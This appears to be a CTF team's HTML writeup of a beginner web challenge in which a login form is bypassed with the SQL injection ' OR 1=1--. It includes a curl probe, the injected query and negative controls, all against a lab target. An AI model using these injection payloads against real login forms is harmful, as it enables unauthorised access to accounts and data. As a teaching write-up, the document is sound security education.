@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Villain's Login · L3m0n CTF 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A login form concatenates user input directly into a SQL query; a single quote and an always-true condition bypass authentication entirely." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/l3m0n-ctf-2026.html">l3m0n-ctf-2026</a> <span aria-hidden="true">/</span> <span>villains-login</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Villain's Login <span class="page-sub">classic SQL injection, OR 1=1 past the password check</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">L3m0n{6decfe706de49799146a988b599e476a}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<p>A 100-point guided lesson teaching SQL injection by pointing straight at the
+bug: a login form that concatenates your input into a query.</p>
+<h2 id="poke-it-with-a-quote"><a class="wu-anchor" href="#poke-it-with-a-quote" aria-hidden="true">#</a>Poke it with a quote</h2>
+<p>The first move on any login form is a lone single quote - not because it
+usually works, but because the error (or lack of one) tells you what&#39;s
+behind it.</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">curl -s -X POST https://beginner.l3m0nctf.xyz/lab/web/villain-login \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  --data-urlencode <span class="hljs-string">&quot;username=&#x27;&quot;</span> --data-urlencode <span class="hljs-string">&quot;password=x&quot;</span></span></span></code></pre>
+      
+    </figure><figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">Database error: unrecognized token: &quot;x'&quot;</code></pre>
+      
+    </figure><p>The quote wasn&#39;t escaped, so it landed in the SQL and broke parsing. The
+wording &quot;unrecognized token&quot; is SQLite&#39;s own, which matters: SQLite comments
+to end-of-line with a bare <code>--</code>, while MySQL wants a trailing space after
+it. Knowing which engine you&#39;re on saves a round of blind guessing.</p>
+<h2 id="the-payload"><a class="wu-anchor" href="#the-payload" aria-hidden="true">#</a>The payload</h2>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">username: ' OR 1=1--
+password: (anything)</code></pre>
+      
+    </figure><figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">sql</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-sql">SELECT * FROM users WHERE username = '' OR 1=1--' AND password = 'x'</code></pre>
+      
+    </figure><p><code>--</code> comments out the password check, <code>1=1</code> matches every row, and the
+first row back is <code>dr_doomberry</code> - &quot;Supreme Villain&quot; - whose dashboard
+prints &quot;today&#39;s secret plan code,&quot; which is our flag.</p>
+
+<div class="wu-admon wu-admon-pitfall">
+      <p class="wu-admon-h">Pitfall</p>
+      <p>No real dead end here, but two of my own detectors nearly lied to me:</p>
+<ul>
+<li><strong>Flag grep false positive.</strong> Every page on this lesson, including the
+denied page, carries <code>&lt;div&gt;Flag format: L3m0n{32 hex characters}&lt;/div&gt;</code>
+in its footer. Grepping loosely for <code>L3m0n{</code> &quot;matches&quot; the denied page
+too. Matching the real shape, <code>L3m0n\{[0-9a-f]{32}\}</code>, fixes it.</li>
+<li><strong>Message extractor blind spot.</strong> My regex for the response message was
+tuned to the failure markup (<code>cp-msg bad</code>), and the success dashboard
+uses a different block entirely, so it silently returned nothing on the
+one request that actually worked. Two detectors disagreeing is a signal
+that at least one of them is wrong - worth building in from the start.</li>
+</ul>
+
+    </div>
+
+<div class="wu-admon wu-admon-note">
+      <p class="wu-admon-h">Note</p>
+      <p>Negative controls, to make sure the flag is actually gated and not just
+unconditionally served: <code>&#39; OR 1=2--</code> (escapes the quote but is false) and
+the real username with a wrong password both deny. Only the true
+condition opens the door.</p>
+
+    </div>
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#poke-it-with-a-quote">Poke it with a quote</a></li><li><a href="#the-payload">The payload</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="rsa-cube.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">RSA CUBE</span></a>
+    <a class="wu-pager-link wu-pager-next" href="secret-decoder-ring.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Secret Decoder Ring</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
